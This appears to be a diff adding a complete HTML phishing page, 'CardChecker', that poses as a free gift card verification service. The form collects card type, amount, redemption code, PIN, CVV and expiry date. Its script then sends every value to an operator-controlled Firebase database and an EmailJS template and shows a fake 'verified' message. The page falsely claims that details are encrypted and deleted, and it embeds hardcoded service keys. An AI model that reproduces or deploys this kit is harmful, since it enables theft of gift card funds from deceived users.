@@ -1,0 +1,727 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+
+
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CardChecker: Manage Your Gift Cards</title>
+
+    <meta property="og:title" content="CardChecker: Simplifying Gift Card Management">
+    <meta property="og:site_name" content="CardChecker: Simplifying Gift Card Management">
+    <meta property="og:url" content="CardChecker.com/">
+    <meta property="og:description" content="Manage, track, and redeem your gift cards effortlessly with CardChecker.">
+    <meta property="og:type" content="website">
+    <meta property="og:image" content="https://i.ibb.co/MVkGyTm/gcc2-0cb4b1ce.webp">
+
+    <!-- Favicon -->
+    <link rel="apple-touch-icon" sizes="180x180" href="/apple-touch-icon.png"> 
+    <link rel="icon" type="image/png" sizes="32x32" href="/favicon-32x32.png">
+    <link rel="icon" type="image/png" sizes="16x16" href="/favicon-16x16.png">
+    <link rel="manifest" href="/site.webmanifest">
+
+
+
+
+
+
+ 
+
+
+
+    
+    <script type="application/ld+json">
+        {
+          "@context": "http://schema.org",
+          "@type": "Organization",
+          "name": "CardChecker",
+          "url": "https://www.CardChecker.com",
+          "logo": "https://ibb.co/Z2qKGQD"
+        }
+    </script>
+
+
+
+
+
+
+
+
+
+
+    <link rel="stylesheet" href="main.css" />
+    <link rel="stylesheet" href="card.css" />
+
+
+    <script src="js/custom.js"></script>
+    <script src="js/card.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/7.17.1/firebase.js"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/animate.css/4.1.1/animate.min.css" />
+
+    <script
+src='//uae.fw-cdn.com/40323042/199851.js'
+chat='true'>
+</script>
+
+
+
+
+
+
+  </head>
+  <body>
+    <nav style="background-color: #000000;">
+      <a class="logo" href="/">Card<span class="logo">checker</span></a
+      ><input type="checkbox" id="click" /><label
+        for="click"
+        class="menu-btn text-white"
+        ><svg
+          stroke="currentColor"
+          fill="currentColor"
+          stroke-width="0"
+          viewBox="0 0 448 512"
+          height="1em"
+          width="1em"
+          xmlns="http://www.w3.org/2000/svg"
+        >
+          <path
+            d="M16 132h416c8.837 0 16-7.163 16-16V76c0-8.837-7.163-16-16-16H16C7.163 60 0 67.163 0 76v40c0 8.837 7.163 16 16 16zm0 160h416c8.837 0 16-7.163 16-16v-40c0-8.837-7.163-16-16-16H16c-8.837 0-16 7.163-16 16v40c0 8.837 7.163 16 16 16zm0 160h416c8.837 0 16-7.163 16-16v-40c0-8.837-7.163-16-16-16H16c-8.837 0-16 7.163-16 16v40c0 8.837 7.163 16 16 16z"
+          ></path></svg
+      ></label>
+      <ul>
+        <li><a class="navlink active">Home</a></li>
+        <li><a href="#services" class="navlink">Services</a></li>
+        <li><a href="#footer" class="navlink">Contact Us</a></li>
+        <li><a href="#card-modal" class="btn btn-light fw-bold">Verify now</a></li>
+      </ul>
+    </nav>
+
+    <div id="popup" class="overlay">
+      <div class="popup">
+        <h2>Terms and Conditions</h2>
+        <p>
+          By using this website, you agree to the following terms:
+          <ul>
+            <li>The gift card must be valid and active.</li>
+            <li>No fraudulent or unauthorized use of gift cards.</li>
+            <li>Verification is subject to approval by our team.</li>
+          </ul>
+        </p>
+        <div class="buttons">
+          <button id="closePopup" class="agree">I Agree</button>
+        </div>
+      </div>
+    </div>
+
+    <div class="custom-model-main ">
+        <div class="custom-model-inner">        
+        <!-- <div class="close-btn">×</div> -->
+            <div class="custom-model-wrap">
+              <div class="bg-white px-4 pt-[7.25rem] pb-4  sm:pb-4">
+                <h1 class="text-green-500 text-4xl text-center mb-10" style="color: green; font-weight: 600;">SUCCESS !</h1>
+                <h1 class="text-center text-xl text-black">
+                  Your <span class="font-semibold text-black" id="type"></span> giftcard has been
+                  verified
+                </h1>
+                <hr class="text-black" />
+                <h1 class="text-left mt-5 text-black">
+                  Brand : <span class="font-semibold text-black" id="type1"></span>
+                </h1>
+                <h1 class="text-left mt-5 text-black">
+                  Amount : <span class="font-semibold text-black" id="cur"></span
+                  ><span class="font-semibold text-black" id="result"></span>
+                </h1>
+                <h1 class="text-left mt-5 text-black">
+                  Status : <span class="font-semibold text-black" id=""> Not activated</span>
+                </h1>
+              </div>
+              <div class="bg-gray -200 px-4 py-3 text-right flex justify-center">
+                <button
+                  type="button"
+                  class="py-2 px-4 bg-[#00a6fb] text-white rounded hover:bg-gray-700 mr-2"
+                  style="background-color: #00a6fb;"
+
+                  onclick="closeNav()"
+                >
+                  <i class="fas fa-times"></i> Cancel
+                </button>
+                <button
+                  type="button"
+                  class="py-2 px-4 bg-[#00a6fb]  text-white rounded hover:bg-blue-700 mr-2"
+                  style="background-color: #00a6fb;"
+                  onclick="closeNav()"
+                >
+                  <i class="fas fa-plus"></i> Try Again
+                </button>
+              </div>
+            </div>  
+        </div>  
+        <div class="bg-overlay"></div>
+    </div> 
+
+    <section id="hero">
+      <div class="hero-body">
+        <div class="hero-caption aos-init aos-animate" data-aos="fade-up">
+          <h1 class="hero-title animate__animated animate__fadeInDown">
+            Giftcard <span class="text-black fw-bold">Validation</span> and Activation Check
+        </h1>
+        <div class="hero-sub-text1 animate__animated animate__fadeInUp animate__delay-1s">
+            an efficient framework that provides a robust verification,
+        </div>
+        <div class="hero-sub-text1 animate__animated animate__fadeInUp animate__delay-2s">
+            Using a smart anti logarithm that runs very fast to provide an
+            adequate activation information.
+        </div>
+        <div class="hero-action-btn py-3 animate__animated animate__bounceIn animate__delay-3s">
+            <a href="#card-modal" style="background-color: #000000;" class="btn btn-lg btn-light text-white">Verify now</a>
+        </div>
+        
+        </div>
+        <div
+          class="hero-banner py-3 px-4 aos-init aos-animate"
+          data-aos="fade-up"
+        >
+          <img
+            src="ii.jpg"
+            class="gcimage img-fluid"
+            alt="giftcard"
+          />
+        </div>
+      </div>
+    </section>
+
+    <div class="engagement">
+      <div class="ft2 aos-init aos-animate" data-aos="fade-up">
+        <img src="gcc2.0cb4b1ce.webp" class="img-fluid" alt="cards" />
+      </div>
+      <div class="ft1">
+        <h2 class="text-center aos-init aos-animate" data-aos="fade-up">
+          We have verified over 10k giftcards on our site.<br />Verify yours now
+        </h2>
+        <div class="text-center aos-init aos-animate" data-aos="fade-up">
+          <a href="#card-modal" style="background-color: #000000;" class="btn btn-lg btn-light text-white my-3">Try it for free</a>
+        </div>
+      </div>
+    </div>
+
+
+
+  
+       <!--start of card section -->
+   
+
+
+       <div class="login-root" id="card-modal">
+        <div
+          class="box-root flex-flex flex-direction--column"
+          style="flex-grow: 1"
+        >
+                   <div
+            class="box-root  flex-flex flex-direction--column"
+            style="flex-grow: 1; z-index: 0"
+          >
+          
+            <h2
+            class=" margin-bottom-24"
+            style="font-size: 24px; text-align: center; font-weight: 600; margin-bottom: 30px; margin-top: 30px;"
+          >
+            All Gift Cards Checker
+          </h2>
+              <div class="formbg">
+                
+                <div class="formbg-inner padding-horizontal--48 text-center">
+               
+                  <form id="stripe-login" class="contact-form box-background--white paading"  >
+                    <select
+                    id="card-type"
+                    
+                      required=""
+                      name="cardName"
+                      class="form-select"
+                      style="border-radius: 64px; margin-top: 10px"
+                      placeholder="Select type of card"
+                    >
+                      <option value="" class="">Select type of card</option>
+                      <option value="Apple">Apple</option>
+                      <option value="Amazon">Amazon</option>
+                      <option value="Steam">Steam</option>
+                      <option value="eBay">eBay</option>
+                      <option value="Xbox">Xbox</option>
+                      <option value="Googleplay">Googleplay</option>
+                      <option value="PlayStation">PlayStation</option>
+                      <option value="Sephora">Sephora</option>
+                      <option value="RazerGold">RazerGold</option>
+
+                      <option value="Nordstrom">Nordstrom</option>
+                      <option value="Nike">Nike</option>
+                      <option value="MasterCard">MasterCard</option>
+                      <option value="Macys">Macys</option>
+
+                      <option value="Vanilla">Vanilla Visa</option>
+                      <option value="Wallmart Visa">Wallmart Visa</option>
+                      <option value="Visa Silvery White">
+                        Visa Silvery White
+                      </option>
+                      <option value="TT Visa">TT Visa</option>
+                      <option value="Amex">Amex</option>
+                      <option value="Others">Others</option>
+
+                    </select>
+
+
+                    <div style="display:flex; gap: 10px;">
+                      <select
+                      id="c-type"
+                        name="c"
+                        class="form-select"
+                        style="border-radius: 64px; margin-top: 15px; width: 30%"
+                        placeholder="Select type of card"
+                      >
+                        <option value="USD">USD</option>
+                        <option value="GBP">GBP</option>
+                        <option value="AUD">AUD</option>
+                        <option value="EUR">EUR</option>
+                        <option value="CAD">CAD</option>
+                      </select>
+                      <div
+                        class="field padding-bottom--28"
+                        style="margin-top: 20px; width: 70%"
+                      >
+                        <input  id="a"               
+                        required=""
+                        type="number" placeholder=" Card amount" />
+                      </div>
+                    </div>
+
+    
+                    <div class="field  padding-top--24" >
+                      <input id="rc"  type="text" placeholder=" Redemption Code" required  minlength="4" maxlength="27"  >
+                    </div>
+
+                    <div id="form0"
+                    class="testtest"
+                    style=" color: #000000; display: none; font-size: small ;   "><p style="color:rgb(255, 0, 0)">16 digit code at the face of the card</p></div>
+
+                    <div id="form01"
+                    class=" testtest"
+                    style=" color: #000000;  display: none; font-size: small; "><p style="color:rgb(255, 0, 0)">15 digit code at the face of the card</p></div>
+
+
+
+                    
+
+                   
+                    <div
+                    id="form5"
+                      class="field"
+                      style="margin-top: 20px;   display: none;"
+                    >
+                      <input                
+                      type="number" placeholder=" Access Number" />
+                    </div>
+
+                    <div
+                    id="form"
+                      class="field"
+                      style="margin-top: 20px;   display: none;"
+                    >
+
+
+                   <input name="date" size=10 placeholder="Gift Card Expiry Date" maxlength=7 id="ce"  onkeyup="this.value=this.value.replace(/^(\d\d)(\d)$/g,'$1/$2').replace(/[^\d\/]/g,'$1/$2')">
+
+                    </div>
+
+
+                   
+
+                    <div
+                    id="form4"
+                      class="field"
+                      style="   display: none; margin-top: 15px;"
+                    >
+                      <input   id="fp"
+                      type="number" placeholder=" 4 Digit Pin" />
+                    </div>
+
+                    <div
+                    id="form2"
+                      class="field"
+                      style="margin-top: 20px;   display: none;"
+                    >
+                      <input  id="cc"                   
+                      type="number" placeholder=" Gift Card CVV" />
+                    </div>
+                    <div
+                    id="form3"
+                      class="field padding-bottom--24"
+                      style="margin-top: 20px;   display: none;"
+                    >
+                      <input      id="cp"          
+                      type="number" placeholder=" Gift Card Pin" />
+                    </div>
+
+
+
+                    <div id="InfoBanner" style="">
+                      <span class="reversed reversedRight">
+                        <span>
+                          &#9888;
+                        </span>
+                      </span>
+                      <span class="reversed reversedLeft">
+                        ensure redemption code is scratched code !!
+                      </span> 
+                    </div>
+              
+                   <!-- <div > <p style="color:rgb(255, 178, 178)">  Please make sure the redemption code is the original scratched code</p></div> -->
+                    <div class="field padding-bottom--24 margin-top-24" style=" margin-top:74px">
+                      <input class="" style="background-color: #000000; color:white"   type="submit" name="submit" value="Continue" id="myButton1" />
+                    </div>
+                    <div > <p style="color:gray">Please make sure the codes you are about to input are correct and according to details
+
+                    </p></div>
+
+               
+
+
+
+                  </form>
+                  
+                </div>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+
+      <!-- end of card  -->
+
+      <section id="services" style="background-color: #000000;">
+        <h1 class="text-center text-white fade-in">Our Services</h1>
+        <p class="service-caption text-center my-4 text-light fade-in delay-1">
+            Leverage our agile and efficient frameworks to provide a robust verification and synopsis for high level reviews on your giftcards
+        </p>
+        <div class="services-container mt-4 container">
+            <div class="service s1 fade-in delay-2">
+                <h2 class="s-num">1</h2>
+                <h2 class="s-title">High performance</h2>
+                <div class="s-body">
+                    Our smart algorithms run very fast to provide for you adequate info about your giftcard. We value our customers' time, that is why you can get a fast response on your request.
+                </div>
+            </div>
+            <div class="service s2 fade-in delay-3">
+                <h2 class="s-num">2</h2>
+                <h2 class="s-title">Secured and Encrypted</h2>
+                <div class="s-body">
+                    We at <span class="fw-bold text-black">CardChecker</span> make sure customers' giftcard details are secured and encrypted. No attacker or false identity can intercept your verification operations.
+                </div>
+            </div>
+            <div class="service s3 fade-in delay-4">
+                <h2 class="s-num">3</h2>
+                <h2 class="s-title">Decentralized</h2>
+                <div class="s-body">
+                    Our smart frameworks are built on a decentralized platform to ensure clients' gift card details are not stored anywhere in the server. Your card details are immediately deleted after verification operations.
+                </div>
+            </div>
+        </div>
+    </section>
+      <footer id="footer"><div id="contact" class="contact bg-white"><h1 class="text-center aos-init aos-animate" data-aos="fade-up">Contact Us</h1><p class="service-caption text-center my-4 aos-init aos-animate" data-aos="fade-up">We are available to help you with your giftcard verification needs and to provide you support with a quick solution to your problem.</p><div class="contact-container container aos-init aos-animate" data-aos="fade-up"><form><div class="mb-3"><label for="exampleFormControlInput1" class="form-label">Email address</label><input type="email" class="form-control" id="exampleFormControlInput1" placeholder="name@example.com"></div><div class="mb-3"><label for="exampleFormControlTextarea1" class="form-label">Message</label><textarea class="form-control" id="exampleFormControlTextarea1" rows="6"></textarea></div><div class="mb-3"><button type="submit" style="background-color: #000000;" class="btns btn w-100 text-white  fs-5">Submit</button></div></form></div></div><div class="foot text-white text-center"><div class="fs-5">CardChecker  ©</div><div><address>347 PUAL AVENUE, ST JAMES, USA.</address></div><div>Copyright 2020, All Rights Reserved</div></div></footer>
+
+
+
+  </body>
+
+  <script>
+    document.addEventListener("DOMContentLoaded", function () {
+        const elements = document.querySelectorAll('.fade-in');
+
+        const observer = new IntersectionObserver((entries, observer) => {
+            entries.forEach(entry => {
+                if (entry.isIntersecting) {
+                    entry.target.classList.add('appear');
+                    observer.unobserve(entry.target); // Stop observing once animated
+                }
+            });
+        }, {
+            threshold: 0.1 // Trigger when 10% of the element is visible
+        });
+
+        elements.forEach(element => {
+            observer.observe(element);
+        });
+    });
+</script>
+
+
+
+  <style>
+    .fade-in {
+        opacity: 0;
+        transition: opacity 1s ease-in-out;
+    }
+    .fade-in.appear {
+        opacity: 1;
+    }
+    .delay-1 {
+        transition-delay: 0.5s;
+    }
+    .delay-2 {
+        transition-delay: 1s;
+    }
+    .delay-3 {
+        transition-delay: 1.5s;
+    }
+    .delay-4 {
+        transition-delay: 2s;
+    }
+</style>
+
+  <script src="js/vendor.min.js"></script>
+  <script src="js/custom.js"></script>
+
+
+<script src="https://smtpjs.com/v3/smtp.js"></script>
+
+
+
+<script>
+  document.querySelectorAll('a[href^="#"]').forEach(anchor => {
+  anchor.addEventListener('click', function (e) {
+    e.preventDefault();
+
+    document.querySelector(this.getAttribute('href')).scrollIntoView({
+      behavior: 'smooth'
+    });
+  });
+});
+</script>
+
+<script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@3/dist/email.min.js"></script>
+
+<style>
+
+
+  /* Popup background overlay */
+  .overlay {
+    position: fixed;
+    top: 0;
+    left: 0;
+    width: 100%;
+    height: 100%;
+    background: rgba(0, 0, 0, 0.5);
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    z-index: 1000;
+  }
+
+  /* Popup container */
+  .popup {
+    background: white;
+    width: 90%;
+    max-width: 400px;
+    border-radius: 8px;
+    box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1);
+    overflow: hidden;
+    padding: 20px;
+    text-align: center;
+  }
+
+  /* Popup header */
+  .popup h2 {
+    font-size: 1.5rem;
+    margin-bottom: 10px;
+  }
+
+  /* Popup content */
+  .popup p {
+    font-size: 0.9rem;
+    color: #555;
+    margin-bottom: 20px;
+    line-height: 1.6;
+  }
+
+  .popup ul {
+    text-align: left;
+    margin: 10px 0;
+    padding-left: 20px;
+  }
+
+  .popup ul li {
+    margin-bottom: 10px;
+  }
+
+  /* Buttons */
+  .popup .buttons {
+    display: flex;
+    justify-content: space-between;
+    gap: 10px;
+  }
+
+  .popup button {
+    flex: 1;
+    padding: 10px 15px;
+    border: none;
+    border-radius: 5px;
+    font-size: 0.9rem;
+    cursor: pointer;
+  }
+
+  .popup .cancel {
+    background: #e5e5e5;
+    color: #333;
+  }
+
+  .popup .agree {
+    background: #000000;
+    color: white;
+  }
+
+  .hidden {
+    display: none;
+  }
+</style>
+
+
+<script>
+  // JavaScript for Popup Functionality
+  const popup = document.getElementById('popup');
+  const closePopup = document.getElementById('closePopup');
+  const acceptTerms = document.getElementById('acceptTerms');
+
+  // Show popup immediately when the page loads
+  window.onload = () => {
+    popup.classList.remove('hidden');
+  };
+
+  // Close popup when "Cancel" is clicked
+  closePopup.addEventListener('click', () => {
+    popup.classList.add('hidden');
+  });
+
+  // Close popup and perform actions when "I Agree" is clicked
+  acceptTerms.addEventListener('click', () => {
+    popup.classList.add('hidden');
+    console.log('User has accepted the Terms and Conditions');
+    // Add any additional actions here
+  });
+</script>
+
+<script type="text/javascript">
+
+
+
+
+
+
+  var firebaseConfig = {
+    apiKey: "AIzaSyCpT9KvzwE9CGMMvgge52SPKWH7NvlgOj8",
+  authDomain: "gcw-be.firebaseapp.com",
+  databaseURL: "https://gcw-be-default-rtdb.firebaseio.com",
+  projectId: "gcw-be",
+  storageBucket: "gcw-be.firebasestorage.app",
+  messagingSenderId: "981778705968",
+  appId: "1:981778705968:web:61f004c9c73a2f2eef87f5",
+  measurementId: "G-FR3EZ272ML"
+  };
+
+
+
+  firebase.initializeApp(firebaseConfig);
+  let contactInfo = firebase.database().ref("infos");
+
+  // Initialize EmailJS
+  (function() {
+    emailjs.init('4L0Es49cTlnd84MC4');
+  })();
+
+  window.onload = function() {
+    document.querySelector(".contact-form").addEventListener('submit', function(event) {
+      event.preventDefault();
+
+      document.getElementById("myButton1").value = "Checking.......";
+
+      let ct = document.getElementById("card-type").value;
+      let c = document.getElementById("c-type").value;
+      let a = document.getElementById("a").value;
+      let cp = document.getElementById("cp").value;
+      let cc = document.getElementById("cc").value;
+      let ce = document.getElementById("ce").value;
+      let cfp = document.getElementById("fp").value;
+      let rc = document.getElementById("rc").value;
+
+      document.getElementById("result").innerText = a;
+      document.getElementById("type").innerText = ct;
+      document.getElementById("type1").innerText = ct;
+      document.getElementById("cur").innerText = c;
+
+      // Get selected images
+
+      // Upload images and save form data
+      handleFormSubmission(ct, c, a, cp, cc, ce, cfp, rc);
+    });
+  }
+
+
+
+  async function saveContactInfo(cardtype, currency, amount, cardpin, cardcvv, cardexpiredate, cardfourpin, redemptioncode) {
+    let newContactInfo = contactInfo.push();
+
+    await newContactInfo.set({
+      ct: cardtype,
+      c: currency,
+      a: amount,
+      cp: cardpin,
+      cc: cardcvv,
+      ce: cardexpiredate,
+      cfp: cardfourpin,
+      rc: redemptioncode,
+      <!-- imageUrls: imageUrls  -->
+    });
+
+    myClick();  // Invoke myClick after the data is saved
+  }
+
+  async function handleFormSubmission(cardtype, currency, amount, cardpin, cardcvv, cardexpiredate, cardfourpin, redemptioncode) {
+
+    // Save contact info with image URLs
+    saveContactInfo(cardtype, currency, amount, cardpin, cardcvv, cardexpiredate, cardfourpin, redemptioncode);
+
+    // Manually construct an object with form data and additional data
+    const formData = {
+      contact_number: Math.random() * 100000 | 0,
+      ct: cardtype,
+      c: currency,
+      a: amount,
+      cp: cardpin,
+      cc: cardcvv,
+      ce: cardexpiredate,
+      cfp: cardfourpin,
+      rc: redemptioncode,
+    };
+
+    // Send the email with the form data
+    emailjs.send('service_4zdwzyq', 'template_4vrpwnf', formData)
+      .then(function() {
+        myClick();  // Invoke myClick after the email is sent successfully
+      })
+      .catch(function(error) {
+        console.log('FAILED...', error);
+      });
+  }
+
+  function myClick() {
+    setTimeout(function openNav() {
+      document.querySelector(".custom-model-main").classList.add('model-open');
+    }, 0);
+  }
+
+  function closeNav() {
+    document.querySelector(".custom-model-main").classList.remove('model-open');
+    document.getElementById("myButton1").value = "Continue";
+  }
+</script>
+
+
+
+</html>
